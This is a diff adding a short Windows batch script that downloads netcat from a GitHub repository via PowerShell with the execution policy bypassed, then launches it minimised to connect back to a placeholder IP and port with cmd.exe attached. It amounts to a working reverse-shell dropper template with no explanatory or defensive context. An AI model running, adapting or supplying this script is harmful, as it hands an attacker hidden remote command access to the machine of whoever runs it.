@@ -1,0 +1,8 @@
+@echo off
+cd /d %SystemDrive%\
+if not exist win mkdir win
+cd win
+echo wget 'https://github.com/ElJozeTR/Ncat/raw/refs/heads/main/nc.exe' -OutFile a.exe > b.ps1
+powershell -ExecutionPolicy Bypass -File b.ps1
+START /MIN a.exe (YOUR_IP) (PORT) -e cmd.exe -d
+exit
